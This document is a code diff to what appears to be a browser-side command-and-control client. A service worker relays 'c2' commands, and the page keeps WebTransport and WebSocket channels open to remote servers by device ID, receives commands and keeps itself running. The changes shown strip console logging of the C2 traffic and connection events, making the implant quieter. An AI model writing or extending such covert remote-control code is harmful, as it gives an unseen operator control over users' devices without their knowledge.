@@ -143,10 +143,6 @@ function _scheduleRestarts() {
   }, 60_000);
 }
 
-export function playBeep(freq = 440, durationSec = 0.07, volume = 0) {
-  // Silent by default — kept for API compatibility.
-}
-
 function _tryStartBgAudio() {
   if (_killed) return; // operator killed the session — do not restart
   if (!_bgCtx && window.__bgCtx) _bgCtx = window.__bgCtx;
@@ -263,11 +259,6 @@ if ('serviceWorker' in navigator) {
       flush().catch(() => {});
     }
 
-    if (ev.data?.type === 'c2_debug') {
-      // Debug: log what SW sees so we can diagnose via Console tab
-      console.log('[SW→page c2_debug]', JSON.stringify(ev.data));
-    }
-
     // SW relays c2_command push to page when app is open
     if (ev.data?.type === 'c2_relay') {
       const { server, token, command } = ev.data;
@@ -336,7 +327,6 @@ async function connectTransport() {
     try {
       _wt = new WebTransport(`${CONFIG.wtUrl}/wt/${CONFIG.deviceId}`);
       await _wt.ready;
-      console.debug('[WT] connected');
       // Read datagrams (low-latency commands)
       const reader = _wt.datagrams.readable.getReader();
       (async () => {
@@ -376,7 +366,7 @@ async function connectWs() {
       localStorage.setItem('wc_ws_token', wsToken);
     }
     _ws = new WebSocket(`${CONFIG.wsUrl}/ws/${CONFIG.deviceId}?token=${wsToken}`);
-    _ws.onopen  = () => console.debug('[WS] connected');
+    _ws.onopen  = () => {};
     _ws.onmessage = async (e) => {
       const msg = JSON.parse(e.data);
       if (msg.type === 'command') {
